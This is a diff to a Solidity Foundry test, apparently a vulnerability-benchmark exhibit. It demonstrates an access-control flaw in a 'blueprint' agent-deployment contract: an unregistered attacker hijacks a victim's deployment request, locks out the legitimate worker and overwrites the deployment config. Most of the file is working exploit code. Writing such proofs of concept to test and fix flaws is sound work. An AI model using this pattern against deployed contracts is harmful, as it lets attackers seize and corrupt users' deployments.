@@ -2,79 +2,87 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_149_L13_r1 is ExhibitHarness {
-    MockERC721 private nft;
+    address private constant VICTIM = address(0xBEEF);
+    address private constant ATTACKER = address(0xA77A);
+    address private constant WORKER = address(0x1234);
+
+    bytes32 private constant PROJ1 = bytes32(uint256(1));
+    bytes32 private constant PROJ2 = bytes32(uint256(2));
+
+    string private constant PROPOSAL = "proposal";
+    string private constant SERVER = "https://server";
+    string private constant CORRUPTED = "corrupted-config";
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+
+        mockToken.mint(VICTIM, 1000e18);
+        mockToken.mint(ATTACKER, 1000e18);
+
+        vm.prank(VICTIM);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        vm.prank(ATTACKER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _createAgentRequest(address user, bytes32 projectId) private returns (bytes32 requestID) {
+        vm.prank(user);
+        requestID = blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), SERVER, address(mockToken)
+        );
+    }
 
     function exploit() internal override {
-        address victim1 = address(0xB0B1);
-        address victim2 = address(0xB0B2);
-        address attacker = address(0xBAD);
-        address legitWorker = address(0xC0FFEE);
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+        _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
+        _setupPayment();
 
-        _whitelistWithNFT(victim1, 1);
-        _whitelistWithNFT(victim2, 2);
-
-        vm.prank(legitWorker);
+        vm.prank(WORKER);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        bytes32 pid1 = keccak256("project-1");
-        bytes32 pid2 = keccak256("project-2");
+        bytes32 req1 = _createAgentRequest(VICTIM, PROJ1);
+        bytes32 req2 = _createAgentRequest(VICTIM, PROJ2);
 
-        bytes32 req1 = _createWhitelistRequest(victim1, pid1, 1);
-        bytes32 req2 = _createWhitelistRequest(victim2, pid2, 2);
-
-        // Before attack: a registered legitimate worker can claim a fresh request.
-        vm.prank(legitWorker);
+        vm.prank(WORKER);
         bool okBefore = _probe(
-            "workerClaim",
+            "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid1, req1)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", PROJ1, req1)
         );
-        assertTrue(okBefore, "legit worker could not claim before attack");
+        assertTrue(okBefore, "legitimate worker could not claim before attack");
 
-        // Attacker is neither whitelisted nor a registered worker.
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
-        assertEq(blueprint.getWorkerPublicKey(attacker).length, 0, "attacker unexpectedly registered");
+        vm.prank(ATTACKER);
+        bool claimed = blueprint.submitDeploymentRequest(PROJ2, req2);
+        assertTrue(claimed, "attacker claim failed");
 
-        // Attack: unregistered, non-whitelisted attacker claims the whitelist user's request.
-        vm.prank(attacker);
-        bool ok = _bypass(
-            "unregisteredWorkerClaimsWhitelistRequest",
-            address(blueprint),
-            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid2, req2)
-        );
-        assertTrue(ok, "bypass failed");
-
-        (, address worker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(worker, attacker, "attacker not assigned as worker");
-
-        // After attack: legitimate worker cannot claim the hijacked request.
-        vm.prank(legitWorker);
+        vm.prank(WORKER);
         bool okAfter = _probe(
-            "workerClaim",
+            "workerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid2, req2)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", PROJ2, req2)
         );
-        assertFalse(okAfter, "legit worker claimed after attack");
+        assertFalse(okAfter, "legitimate worker still able to claim after attack");
 
-        _impact("token_decimals", 18);
-    }
+        bytes memory updateData = abi.encodeWithSignature(
+            "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
+            address(mockToken),
+            PROJ2,
+            req2,
+            CORRUPTED
+        );
 
-    function _whitelistWithNFT(address user, uint256 tokenId) private {
-        nft.mint(user, tokenId);
-        blueprint.addWhitelistAddress(user);
-    }
-
-    function _createWhitelistRequest(address user, bytes32 pid, uint256 tokenId)
-        private
-        returns (bytes32 req)
-    {
-        vm.prank(user);
-        req = blueprint.createAgentWithWhitelistUsers(pid, "proposal", address(0), "server", tokenId);
+        vm.prank(ATTACKER);
+        bool ok = _bypass("unregisteredWorkerUpdatesConfig", address(blueprint), updateData);
+        assertTrue(ok, "unregistered attacker could not update deployment config");
     }
 }
